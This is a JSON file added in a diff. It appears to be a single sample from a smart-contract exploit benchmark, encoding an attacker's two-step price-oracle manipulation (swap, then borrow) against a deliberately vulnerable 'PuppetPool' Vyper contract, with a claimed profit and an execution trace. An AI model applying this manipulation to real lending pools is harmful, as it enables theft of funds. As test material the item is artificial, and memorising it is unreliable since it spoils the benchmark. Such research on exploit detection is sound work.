@@ -1,0 +1,74 @@
+{
+  "schema_version": 1,
+  "action_schema_version": 1,
+  "sample_id": "puppet/Vuln_PuppetPool.vy",
+  "dataset_version": "rq3-extended-v2",
+  "engine_version": "v2-extended",
+  "mode": "D",
+  "seed": 3,
+  "setup_id": "puppet/Vuln_PuppetPool.vy",
+  "actions": [
+    {
+      "k": "swap",
+      "by": "attacker",
+      "token": "DVT",
+      "amount": {
+        "$tuple": [
+          "bal",
+          "ETH",
+          "self"
+        ]
+      }
+    },
+    {
+      "k": "call",
+      "by": "attacker",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "borrow(uint256,address)"
+        }
+      },
+      "args": [
+        {
+          "$tuple": [
+            "bal",
+            "ETH",
+            "self"
+          ]
+        },
+        {
+          "$tuple": [
+            "a",
+            "attacker"
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "10000000000000000000"
+          }
+        ]
+      }
+    }
+  ],
+  "oracle_claim": {
+    "oracle": "O1",
+    "profit_usd": 19408.103670347173,
+    "victim_loss_usd": 0.0,
+    "functions": [
+      "borrow"
+    ]
+  },
+  "expected_effect": {
+    "o1": true,
+    "o2": false
+  },
+  "trace": [
+    "attacker: amm.swap(DVT, balance(ETH, self))",
+    "attacker: target.borrow(balance(ETH, self), attacker) value=10e18"
+  ],
+  "artifact_hash": "7cca1bef95cce5e74b4eb0da9aff86ede557271bd8b7f5c445590bba68475201"
+}
